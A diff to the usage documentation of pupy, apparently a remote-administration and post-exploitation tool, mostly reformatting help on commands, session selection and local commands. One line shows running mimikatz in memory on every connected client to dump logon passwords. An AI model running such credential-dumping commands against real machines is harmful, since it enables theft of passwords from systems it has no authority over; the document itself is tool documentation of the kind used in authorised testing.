@@ -1,10 +1,9 @@
-# The shell
 ## Find commands and modules help
-First of all it is important to know that nearly all commands in pupy have a help builtin. So if at any moment you are wondering what a command does you can type your command followed by -h or --help
+First of all it is important to know that nearly all commands in pupy have a help builtin. So if at any moment you are wondering what a command does you can type your command followed by -h or --help.
 ```code
-sessions -h
-jobs -h
-run -h
+>> sessions -h
+>> jobs -h
+>> run -h
 ```
 This is even true for modules ! For example if you want to know how to use the pyexec module type :
 ```code
@@ -100,13 +99,22 @@ screen -S 1674 -X stuff 'this is an example command'$(echo -ne '\015')
 ## Handle multiple clients connected
 By default pupy launch every module you run on all connected clients. This allows for example to run mimikatz on all connected clients and dump passwords everywhere in one command
 ```code
-run memory_exec /usr/share/mimikatz/Win32/mimikatz.exe privilege::debug sekurlsa::logonPasswords exit
+>> run memory_exec /usr/share/mimikatz/Win32/mimikatz.exe privilege::debug sekurlsa::logonPasswords exit
 ```
-To interact with one client, use the "sessions -i" command
+To interact with one client, use the `sessions -i` command.
+- To interact with session 1
 ```code
 >> sessions -i 1
-``` to interact with the session 1
+``` 
+- To interact with all windows 7 only:
 ```code
- sessions -i 'platform:Windows release:7'
-``` to interact with all windows 7 only
-You can find all the available filtering parameters using the get_info module
+>> sessions -i 'platform:Windows release:7'
+``` 
+
+You can find all the available filtering parameters using the get_info module.
+
+## Run local commands
+Start your command with a `!`
+```
+>> !ls
+```
